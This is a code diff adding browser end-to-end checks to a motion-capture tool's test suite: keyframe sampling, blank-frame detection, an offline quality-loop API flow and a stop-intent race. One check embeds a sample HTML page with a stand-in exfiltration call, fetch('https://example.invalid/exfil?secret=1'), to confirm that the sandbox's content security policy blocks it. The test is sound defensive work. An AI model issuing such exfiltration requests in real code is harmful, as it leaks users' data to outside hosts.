@@ -680,6 +680,251 @@ def run_all_checks(out_dir: Path | None = None) -> list[tuple[str, bool, str]]:
                 )
                 record("mid-capture-abort-cleanup", ok_mid_cancel, f"{mid_cancel_res}")
 
+                # 13. Q2 Event-Aware Keyframe Sampling + Blank Frame Detection
+                blank_html = """<!doctype html><html><head>
+                <meta http-equiv="Content-Security-Policy" content="default-src 'none'; script-src 'self' 'unsafe-inline'; style-src 'unsafe-inline'; img-src 'self' data: blob:; connect-src 'none';">
+                <script src="/motion/gsap.min.js"></script><script src="/motion/canvloom-runtime.js"></script>
+                <style>html,body{margin:0;width:100%;height:100%;background:#000000;overflow:hidden;}</style>
+                </head><body><script>const tl=gsap.timeline({paused:true});tl.to({},{duration:2});window.CanvloomMotion.registerTimeline(tl,2);</script></body></html>"""
+                q2_spec = {
+                    "scenes": [
+                        {"id": "s01", "start": 0, "end": 1.0, "visual": "Hero opening"},
+                        {"id": "s02", "start": 1.0, "end": 2.0, "visual": "Explode layers zoom"},
+                    ]
+                }
+                ev_res = page.evaluate(
+                    """async ({richHtml, blankHtml, spec}) => {
+                      const {captureEventAwareKeyframes} = await import('/src/features/motion/motionExporter.ts');
+                      const rich = await captureEventAwareKeyframes({
+                        html: richHtml, durationSec: 2, aspectRatio: '16:9', spec, mode: 'standard'
+                      });
+                      const blank = await captureEventAwareKeyframes({
+                        html: blankHtml, durationSec: 2, aspectRatio: '16:9', spec, mode: 'standard'
+                      });
+                      return {
+                        richStatus: rich.status,
+                        richCount: rich.frames.length,
+                        richEvents: rich.frames.map(f => f.event),
+                        richScenes: rich.sampledScenes,
+                        richBlank: rich.blankFrames,
+                        richMaxW: Math.max(...rich.frames.map(f => f.width)),
+                        blankStatus: blank.status,
+                        blankFrames: blank.blankFrames,
+                        blankCount: blank.frames.length,
+                        remainingIframes: document.querySelectorAll('iframe').length,
+                      };
+                    }""",
+                    {"richHtml": HYBRID_HTML_MULTI_SVG, "blankHtml": blank_html, "spec": q2_spec},
+                )
+                ok_ev = (
+                    ev_res["richStatus"] == "succeeded"
+                    and 2 <= ev_res["richCount"] <= 8
+                    and ev_res["richEvents"][0] == "opening"
+                    and ev_res["richEvents"][-1] == "ending"
+                    and ev_res["richMaxW"] <= 768
+                    and ev_res["richBlank"] == 0
+                    and ev_res["blankStatus"] == "succeeded"
+                    and ev_res["blankFrames"] == ev_res["blankCount"]
+                    and ev_res["remainingIframes"] == 0
+                )
+                record("q2-event-aware-sampling-and-blank-detection", ok_ev, f"{ev_res}")
+
+                # 14. Q2 Security Boundary: Unauthorized External Fetch Blocked by Strict CSP (0 External Requests)
+                external_requests = []
+
+                def _track_ext(req):
+                    if not req.url.startswith(f"http://127.0.0.1:{frontend_port}") and not req.url.startswith("data:") and not req.url.startswith("blob:"):
+                        external_requests.append(req.url)
+
+                page.on("request", _track_ext)
+                malicious_html = """<!doctype html><html><head>
+                <meta http-equiv="Content-Security-Policy" content="default-src 'none'; script-src 'self' 'unsafe-inline'; style-src 'unsafe-inline'; img-src 'self' data: blob:; connect-src 'none';">
+                <script src="/motion/gsap.min.js"></script><script src="/motion/canvloom-runtime.js"></script>
+                <style>html,body{margin:0;width:100%;height:100%;background:#111;color:#fff;}</style>
+                </head><body><div id="box">SAFE</div><script>
+                try { fetch('https://example.invalid/exfil?secret=1').catch(()=>{}); } catch(e) {}
+                const tl=gsap.timeline({paused:true});tl.to('#box',{x:20,duration:2});window.CanvloomMotion.registerTimeline(tl,2);
+                </script></body></html>"""
+                sec_res = page.evaluate(
+                    """async ({html}) => {
+                      const {captureEventAwareKeyframes} = await import('/src/features/motion/motionExporter.ts');
+                      const cap = await captureEventAwareKeyframes({
+                        html, durationSec: 2, aspectRatio: '16:9', mode: 'standard'
+                      });
+                      return { status: cap.status, count: cap.frames.length, remainingIframes: document.querySelectorAll('iframe').length };
+                    }""",
+                    {"html": malicious_html},
+                )
+                page.remove_listener("request", _track_ext)
+                ok_sec = (
+                    sec_res["status"] == "succeeded"
+                    and sec_res["count"] >= 2
+                    and sec_res["remainingIframes"] == 0
+                    and len(external_requests) == 0
+                )
+                record("q2-csp-blocks-external-network", ok_sec, f"{sec_res} external_requests={external_requests}")
+
+                # 15. Q2 Production QualityLoop API E2E (browser capture -> /runs/audit -> /critique no-vision -> /finalize)
+                # Exercises the real Go backend + real Chromium captureEventAwareKeyframes with zero paid calls.
+                ql_e2e = page.evaluate(
+                    """async ({html}) => {
+                      // Register a local dummy non-vision model so routing resolves cleanly without external calls.
+                      const provResp = await fetch('/api/v1/providers', {
+                        method: 'POST',
+                        headers: {'Content-Type': 'application/json'},
+                        body: JSON.stringify({
+                          name: 'Offline Q2 Test Provider',
+                          baseUrl: 'http://127.0.0.1:1',
+                          apiKey: 'sk-offline-test',
+                          channels: [{ protocolType: 'openai.chat', baseUrlMode: 'root' }],
+                        }),
+                      });
+                      const prov = await provResp.json();
+                      await fetch('/api/v1/models', {
+                        method: 'POST',
+                        headers: {'Content-Type': 'application/json'},
+                        body: JSON.stringify({
+                          providerId: prov.id,
+                          channelId: prov.channels[0].id,
+                          providerModelId: 'deepseek-chat',
+                          displayName: 'DeepSeek Offline',
+                          modality: 'text',
+                        }),
+                      });
+
+                      const {createManualAuditRunApi, finalizeMotionRunApi} = await import('/src/api/client.ts');
+                      const {runMotionQualityLoop} = await import('/src/features/motion/qualityLoop.ts');
+
+                      const audit = await createManualAuditRunApi({
+                        currentHtml: html,
+                        prompt: 'Offline E2E audit',
+                        durationSec: 2,
+                        aspectRatio: '16:9',
+                        language: 'en',
+                        mode: 'standard',
+                        routeMode: 'manual',
+                        providerId: prov.id,
+                        channelId: prov.channels[0].id,
+                        model: 'deepseek-chat',
+                      });
+
+                      const finalRes = await runMotionQualityLoop({
+                        runId: audit.runId,
+                        initialRevisionId: audit.revisionId,
+                        initialHtml: html,
+                        initialHtmlSha256: audit.htmlSha256,
+                        durationSec: 2,
+                        aspectRatio: '16:9',
+                        samplingPlan: audit.samplingPlan,
+                        mode: 'standard',
+                        maxRepairRounds: audit.qualityLoop.maxRepairRounds,
+                        locale: 'en',
+                        critiqueRoute: {
+                          routeMode: 'manual',
+                          providerId: prov.id,
+                          channelId: prov.channels[0].id,
+                          model: 'deepseek-chat',
+                        },
+                      });
+
+                      // Also verify accept_draft on a second audit run.
+                      const audit2 = await createManualAuditRunApi({
+                        currentHtml: html,
+                        durationSec: 2,
+                        aspectRatio: '16:9',
+                        mode: 'standard',
+                        routeMode: 'manual',
+                        providerId: prov.id,
+                        channelId: prov.channels[0].id,
+                        model: 'deepseek-chat',
+                      });
+                      const accepted = await finalizeMotionRunApi(audit2.runId, 'accept_draft');
+
+                      return {
+                        auditSource: audit.source,
+                        finalStatus: finalRes.status,
+                        evalStatus: finalRes.critique?.evaluationStatus,
+                        acceptedStatus: accepted.status,
+                        acceptedReason: accepted.stopReason,
+                        remainingIframes: document.querySelectorAll('iframe').length,
+                      };
+                    }""",
+                    {"html": HYBRID_HTML_MULTI_SVG},
+                )
+                ok_ql_e2e = (
+                    ql_e2e["auditSource"] == "manual_audit"
+                    and ql_e2e["finalStatus"] == "degraded"
+                    and ql_e2e["evalStatus"] == "not_evaluated"
+                    and ql_e2e["acceptedStatus"] == "degraded"
+                    and ql_e2e["remainingIframes"] == 0
+                )
+                record("q2-production-audit-api-no-vision-and-accept-draft", ok_ql_e2e, f"{ql_e2e}")
+
+                # 16. Q2 Single Authoritative Stop Intent (accept_draft never races with auto-cancel)
+                stop_race_res = page.evaluate(
+                    """async ({html}) => {
+                      const provs = await (await fetch('/api/v1/providers')).json();
+                      const prov = provs.providers.find(p => p.name === 'Offline Q2 Test Provider');
+                      const {createManualAuditRunApi, finalizeMotionRunApi} = await import('/src/api/client.ts');
+                      const {runMotionQualityLoop} = await import('/src/features/motion/qualityLoop.ts');
+
+                      const audit = await createManualAuditRunApi({
+                        currentHtml: html,
+                        durationSec: 2,
+                        aspectRatio: '16:9',
+                        mode: 'standard',
+                        routeMode: 'manual',
+                        providerId: prov.id,
+                        channelId: prov.channels[0].id,
+                        model: 'deepseek-chat',
+                      });
+
+                      const ctrl = new AbortController();
+                      let stopIntent = null;
+                      const loopPromise = runMotionQualityLoop({
+                        runId: audit.runId,
+                        initialRevisionId: audit.revisionId,
+                        initialHtml: html,
+                        initialHtmlSha256: audit.htmlSha256,
+                        durationSec: 2,
+                        aspectRatio: '16:9',
+                        samplingPlan: audit.samplingPlan,
+                        mode: 'standard',
+                        maxRepairRounds: 1,
+                        locale: 'en',
+                        signal: ctrl.signal,
+                        getStopIntent: () => stopIntent,
+                        onProgress: (p) => {
+                          if (p.phase === 'capturing' && !stopIntent) {
+                            stopIntent = 'accept_draft';
+                            ctrl.abort();
+                          }
+                        },
+                      });
+
+                      const loopResult = await loopPromise;
+                      const accepted = await finalizeMotionRunApi(audit.runId, 'accept_draft');
+                      const dupCancel = await finalizeMotionRunApi(audit.runId, 'cancel');
+
+                      return {
+                        loopReturnedNullOnCallerStop: loopResult === null,
+                        acceptedStatus: accepted.status,
+                        acceptedQLStatus: accepted.qualityLoopStatus,
+                        dupCancelQLStatus: dupCancel.qualityLoopStatus,
+                        remainingIframes: document.querySelectorAll('iframe').length,
+                      };
+                    }""",
+                    {"html": HYBRID_HTML_MULTI_SVG},
+                )
+                ok_stop_race = (
+                    stop_race_res["loopReturnedNullOnCallerStop"] is True
+                    and stop_race_res["acceptedStatus"] == "degraded"
+                    and stop_race_res["acceptedQLStatus"] == "user_accepted_draft"
+                    and stop_race_res["dupCancelQLStatus"] == "user_accepted_draft"
+                    and stop_race_res["remainingIframes"] == 0
+                )
+                record("q2-accept-draft-no-cancel-race", ok_stop_race, f"{stop_race_res}")
+
                 page.close()
                 browser.close()
         finally:
